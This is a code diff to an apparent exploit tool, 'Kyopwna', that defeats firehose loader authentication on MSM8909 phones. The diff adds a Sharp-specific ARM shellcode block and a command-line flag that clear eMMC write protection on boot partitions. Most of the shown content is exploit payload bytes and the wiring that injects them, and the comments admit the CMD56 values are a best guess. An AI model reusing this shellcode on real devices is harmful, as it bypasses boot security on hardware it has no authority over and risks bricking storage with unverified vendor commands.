@@ -8,14 +8,16 @@
 ** Kyopwna **
 MSM8909 firehose loader auth de-auther.
 
-Usage: sudo python3 firehose-deauther.py [--disable-wp]
+Usage: sudo python3 firehose-deauther.py [--disable-wp | --disable-wp-sharp]
 
 Most devices that have already passed SBL1 boot stage will enforce hardware write protection for certain boot partitions.
 Attempting to write something to eMMC via a firehose loader with this enforcement active, will fail the verify readback.
-To clear this protection, pass --disable-wp.
+To clear this protection, pass one of the --disable-wp flags.
 
-This has been tested against the Kyocera E4610's eMMC. Results may vary.
-Though it should be same across most storage devices since the cmds we send (CLR_WRITE_PROT) are SD standard.
+--disable-wp
+    Devices that just need CMD6+CMD29 (most), tested on Kyocera E4610.
+--disable-wp-sharp 
+    Devices that need additional cmds, such as the Sharp SG601SH/NP601SH.
 """
 
 import argparse
@@ -66,9 +68,49 @@ WP_CLEAR = (
     b"\x00\x70\x04\xe3\x82\x77\x40\xe3\x00\x00\xe0\xe3\x38\x00\x87\xe5" # R7=MCI base, clear status
     b"\x00\x10\x01\xe3\xab\x13\x40\xe3\x08\x10\x87\xe5\x46\x1c\x00\xe3" # CMD6: EXT_CSD[171]=0x10
     b"\x0c\x10\x87\xe5\x34\x10\x97\xe5\x80\x08\x11\xe3\xfc\xff\xff\x0a" # CMD6 send + poll ProgDone
+
     b"\x38\x00\x87\xe5\x00\x30\xa0\xe3\x5d\x2c\x00\xe3\x08\x30\x87\xe5" # clear status, R3=0, CMD29
     b"\x0c\x20\x87\xe5\x34\x10\x97\xe5\x80\x08\x11\xe3\xfc\xff\xff\x0a" # CMD29 send + poll ProgDone
     b"\x38\x00\x87\xe5\x01\x39\x83\xe2\x38\x08\x53\xe3\xf6\xff\xff\x3a" # R3+=step, loop if < end
+)
+
+# special CMD56 implementation for "Sharp" devices/eMMCs
+WP_CLEAR_SHARP = (
+    # CMD6 logic as seen above
+    b"\x00\x70\x04\xe3\x82\x77\x40\xe3\x00\x00\xe0\xe3\x38\x00\x87\xe5"
+    b"\x00\x10\x01\xe3\xab\x13\x40\xe3\x08\x10\x87\xe5\x46\x1c\x00\xe3" 
+    b"\x0c\x10\x87\xe5\x34\x10\x97\xe5\x80\x08\x11\xe3\xfc\xff\xff\x0a"
+
+    # building CMD56 "clear WP" payload (unsure of exact values, but best guess?)
+    b"\x38\x00\x87\xe5\x24\x00\x87\xe5" # clear status, DATATIMER
+    b"\x02\x1c\xa0\xe3\x28\x10\x87\xe5" # DATALENGTH = 512
+    b"\x00\x10\xa0\xe3\x08\x10\x87\xe5" # ARG = 0 (write dir)
+    b"\x78\x14\x01\xe3\x0c\x10\x87\xe5" # CMD56|resp|en|data
+    b"\x91\x10\xa0\xe3\x2c\x10\x87\xe5" # DATACTRL = 0x91
+    b"\x00\x20\xa0\xe3\x00\x30\xa0\xe3" # R2 = 0 (ctr), R3 = 0
+    # write loop: 128 words, word[8] = 0x01 (clear flag at byte 32)
+    b"\x34\x10\x97\xe5\x01\x08\x11\xe3\xfc\xff\xff\x1a"  # poll !TxFifoFull
+    b"\x08\x00\x52\xe3\x01\x30\xa0\x03" # if ctr==8: R3=1
+    b"\x80\x30\x87\xe5\x00\x30\xa0\xe3" # write, R3=0
+    b"\x01\x20\x82\xe2\x80\x00\x52\xe3\xf5\xff\xff\x1a" # ctr++; cmp 128; loop
+    b"\x34\x10\x97\xe5\x01\x0c\x11\xe3\xfc\xff\xff\x0a" # poll DataEnd
+    # CMD56 read/drain response (really necessary?)
+    b"\x38\x00\x87\xe5\x24\x00\x87\xe5" # clear status, DATATIMER
+    b"\x02\x1c\xa0\xe3\x28\x10\x87\xe5" # DATALENGTH = 512
+    b"\x93\x10\xa0\xe3\x2c\x10\x87\xe5" # DATACTRL = 0x93 (read)
+    b"\x01\x10\xa0\xe3\x08\x10\x87\xe5" # ARG = 1 (read dir)
+    b"\x78\x14\x01\xe3\x0c\x10\x87\xe5" # CMD56|resp|en|data
+    b"\x00\x20\xa0\xe3" # R2 = 0
+    # read loop: 128 words, discard
+    b"\x34\x10\x97\xe5\x20\x08\x11\xe3\xfc\xff\xff\x0a" # poll RxDataAvail
+    b"\x80\x30\x97\xe5" # LDR R3,[R7,#0x80]
+    b"\x01\x20\x82\xe2\x80\x00\x52\xe3\xf8\xff\xff\x1a" # ctr++; cmp 128; loop
+    b"\x34\x10\x97\xe5\x01\x0c\x11\xe3\xfc\xff\xff\x0a" # poll DataEnd
+
+    # CMD29 logic as seen above
+    b"\x38\x00\x87\xe5\x00\x30\xa0\xe3\x5d\x2c\x00\xe3\x08\x30\x87\xe5"
+    b"\x0c\x20\x87\xe5\x34\x10\x97\xe5\x80\x08\x11\xe3\xfc\xff\xff\x0a"
+    b"\x38\x00\x87\xe5\x01\x39\x83\xe2\x38\x08\x53\xe3\xf6\xff\xff\x3a"
 )
 
 #POOL = (
@@ -210,10 +252,12 @@ def pwn(usb_dev: SaharaUSB, elf: bytes) -> bool:
     return True
 
 
-def build_elf(disable_wp=False):
+def build_elf(disable_wp=False, disable_wp_sharp=False):
     shellcode = SHELLCODE
     if disable_wp:
         shellcode = SHELLCODE[:0x74] + WP_CLEAR + SHELLCODE[0x74:]
+    elif disable_wp_sharp:
+        shellcode = SHELLCODE[:0x74] + WP_CLEAR_SHARP + SHELLCODE[0x74:]
 
     payload = bytearray(HASH_PAYLOAD_SIZE)
     struct.pack_into("<I", payload, EXPLOIT_VTABLE_PTR_OFF, 0x08003520)
@@ -257,9 +301,14 @@ def main():
     parser = argparse.ArgumentParser(
         description="Kyopwna firehose de-auther",
     )
-    parser.add_argument(
+    wp_group = parser.add_mutually_exclusive_group()
+    wp_group.add_argument(
         "--disable-wp", action="store_true",
-        help="Clear eMMC write protection for certain sensitive boot partitions",
+        help="Clear eMMC write protection via CMD6+CMD29 (Kyocera E4610)",
+    )
+    wp_group.add_argument(
+        "--disable-wp-sharp", action="store_true",
+        help="Clear eMMC write protection with additional CMD56 vendor command (Sharp devices)",
     )
     args = parser.parse_args()
 
@@ -271,7 +320,7 @@ def main():
     print("=" * 62)
     print()
 
-    elf = build_elf(disable_wp=args.disable_wp)
+    elf = build_elf(disable_wp=args.disable_wp, disable_wp_sharp=args.disable_wp_sharp)
 
     # connect and deliver
     usb_dev = SaharaUSB()
